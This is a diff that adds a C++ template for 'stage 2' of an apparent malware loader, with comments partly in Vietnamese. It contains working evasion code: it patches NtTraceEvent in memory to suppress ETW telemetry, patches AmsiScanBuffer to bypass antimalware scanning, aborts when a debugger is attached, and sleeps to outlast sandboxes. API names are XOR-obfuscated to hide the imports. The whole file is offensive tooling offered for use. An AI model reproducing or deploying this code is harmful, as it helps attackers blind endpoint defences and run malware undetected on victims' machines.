@@ -1,0 +1,113 @@
+// Slot 2: Combined ETW+AMSI+Anti-Debug (Tier 1)
+// ETW NtTraceEvent patch + AMSI offset patch
+// Note: Suppresses USERLAND ETW (NtTraceEvent/EtwEventWrite). Does NOT blind KERNEL ETW-TI (Threat-Intelligence).
+// Note: check_debugger, sleep_loop, resolve_api_from_dll are in common_utils.cpp.j2
+
+#include <windows.h>
+#include <stdio.h>
+#include <tlhelp32.h>
+
+// Khai báo typedef cho các hàm sẽ resolve động để giữ IAT sạch
+typedef BOOL (WINAPI *pfnVirtualProtect)(LPVOID, SIZE_T, DWORD, PDWORD);
+typedef BOOL (WINAPI *pfnFlushInstructionCache)(HANDLE, LPCVOID, SIZE_T);
+
+BOOL patch_nttraceevent() {
+    // "NtTraceEvent" (ntdll.dll) - Key 0x5B
+    const unsigned char enc_ntdll[]  = { 0x35, 0x2f, 0x3f, 0x37, 0x37, 0x75, 0x3f, 0x37, 0x37 };
+    const unsigned char enc_nttrace[] = { 0x15, 0x2f, 0x0f, 0x29, 0x3a, 0x38, 0x3e, 0x1e, 0x2d, 0x3e, 0x35, 0x2f };
+
+    // NtTraceEvent nằm trong ntdll.dll - phải resolve từ ntdll, KHÔNG phải kernel32
+    FARPROC ptr = (FARPROC)resolve_api_from_dll(enc_ntdll, sizeof(enc_ntdll), enc_nttrace, sizeof(enc_nttrace));
+    if (!ptr) return FALSE;
+
+    // Resolve động VirtualProtect và FlushInstructionCache (kernel32)
+    const unsigned char enc_vp[] = { 0x0d, 0x32, 0x29, 0x2f, 0x2e, 0x3a, 0x37, 0x0b, 0x29, 0x34, 0x2f, 0x3e, 0x38, 0x2f }; // VirtualProtect
+    const unsigned char enc_fic[] = { 0x1d, 0x37, 0x2e, 0x28, 0x33, 0x12, 0x35, 0x28, 0x2f, 0x29, 0x2e, 0x38, 0x2f, 0x32, 0x34, 0x35, 0x18, 0x3a, 0x38, 0x33, 0x3e }; // FlushInstructionCache
+
+    pfnVirtualProtect fnVirtualProtect = (pfnVirtualProtect)resolve_core_api(enc_vp, sizeof(enc_vp));
+    pfnFlushInstructionCache fnFlushInstructionCache = (pfnFlushInstructionCache)resolve_core_api(enc_fic, sizeof(enc_fic));
+
+    if (!fnVirtualProtect || !fnFlushInstructionCache) return FALSE;
+
+#if _WIN64
+    BYTE patch[] = { 0xB8, 0x00, 0x00, 0x00, 0x00, 0xC3 };
+#else
+    BYTE patch[] = { 0xB8, 0x00, 0x00, 0x00, 0x00, 0xC2, 0x20, 0x00 }; // ret 0x20 (8 tham số)
+#endif
+
+    DWORD old = 0;
+    if (fnVirtualProtect((LPVOID)ptr, sizeof(patch), PAGE_EXECUTE_READWRITE, &old)) {
+        memcpy((void*)ptr, patch, sizeof(patch));
+        fnVirtualProtect((LPVOID)ptr, sizeof(patch), old, &old);
+        fnFlushInstructionCache(GetCurrentProcess(), (LPCVOID)ptr, sizeof(patch));
+        DBG("[DEBUG] NtTraceEvent patched (return STATUS_SUCCESS)\n");
+        return TRUE;
+    }
+    return FALSE;
+}
+
+BOOL patch_amsi_classic() {
+    // "amsi.dll" và "AmsiScanBuffer" (Key 0x5B)
+    const unsigned char enc_amsi_dll[]  = { 0x3a, 0x36, 0x28, 0x32, 0x75, 0x3f, 0x37, 0x37 };
+    const unsigned char enc_amsi_scan[] = { 0x1a, 0x36, 0x28, 0x32, 0x08, 0x38, 0x3a, 0x35, 0x19, 0x2e, 0x3d, 0x3d, 0x3e, 0x29 };
+
+    HMODULE amsi = resolve_module_handle(enc_amsi_dll, sizeof(enc_amsi_dll));
+    if (!amsi) {
+        DBG("[DEBUG] amsi.dll not loaded in process - no AMSI scan possible, treating as bypassed\n");
+        return TRUE;
+    }
+    FARPROC ptr = resolve_api_from_module(amsi, enc_amsi_scan, sizeof(enc_amsi_scan));
+    if (!ptr) return FALSE;
+
+    const unsigned char enc_vp[] = { 0x0d, 0x32, 0x29, 0x2f, 0x2e, 0x3a, 0x37, 0x0b, 0x29, 0x34, 0x2f, 0x3e, 0x38, 0x2f }; // VirtualProtect
+    const unsigned char enc_fic[] = { 0x1d, 0x37, 0x2e, 0x28, 0x33, 0x12, 0x35, 0x28, 0x2f, 0x29, 0x2e, 0x38, 0x2f, 0x32, 0x34, 0x35, 0x18, 0x3a, 0x38, 0x33, 0x3e }; // FlushInstructionCache
+
+    pfnVirtualProtect fnVirtualProtect = (pfnVirtualProtect)resolve_core_api(enc_vp, sizeof(enc_vp));
+    pfnFlushInstructionCache fnFlushInstructionCache = (pfnFlushInstructionCache)resolve_core_api(enc_fic, sizeof(enc_fic));
+
+    if (!fnVirtualProtect || !fnFlushInstructionCache) return FALSE;
+
+#if _WIN64
+    BYTE patch[] = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 }; // mov eax, 0x80070057; ret
+#else
+    BYTE patch[] = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC2, 0x18, 0x00 }; // mov eax, 0x80070057; ret 0x18
+#endif
+
+    DWORD old = 0;
+    if (fnVirtualProtect((LPVOID)ptr, sizeof(patch), PAGE_EXECUTE_READWRITE, &old)) {
+        memcpy((void*)ptr, patch, sizeof(patch));
+        fnVirtualProtect((LPVOID)ptr, sizeof(patch), old, &old);
+        fnFlushInstructionCache(GetCurrentProcess(), (LPCVOID)ptr, sizeof(patch));
+        DBG("[DEBUG] AmsiScanBuffer patched (classic)\n");
+        return TRUE;
+    }
+    return FALSE;
+}
+
+void run_stage_2(PayloadContext* ctx) {
+    DBG("[STAGE_2: Combined ETW+AMSI+Anti-Debug]\n");
+
+    // Anti-Analysis: Check if debugger is attached
+    if (check_debugger()) {
+        DBG("[DEBUG] Debugger detected - aborting stage\n");
+        ctx->debugger_detected = true;
+        return;
+    }
+
+    // 1. ETW + AMSI patches applied BEFORE sleep to suppress telemetry during delay
+    BOOL etwOk = patch_nttraceevent();
+    BOOL amsiOk = patch_amsi_classic();
+    ctx->etw_patched = etwOk;
+    ctx->amsi_patched = amsiOk;
+    if (etwOk && amsiOk) {
+        ctx->stage_2_ok = true;
+    } else {
+        DBG("[DEBUG] Telemetry blinding incomplete (etw=%d, amsi=%d)\n", etwOk, amsiOk);
+        ctx->stage_2_ok = false;
+    }
+
+    // 2. Sleep Loop (AS013) - execution delayed while telemetry is actively suppressed
+    DBG("[DEBUG] Starting sleep loop ({{ sleep_duration | default(5) }} seconds)\n");
+    sleep_loop({{ sleep_duration | default(5) }});
+    DBG("[DEBUG] Sleep loop completed\n");
+}
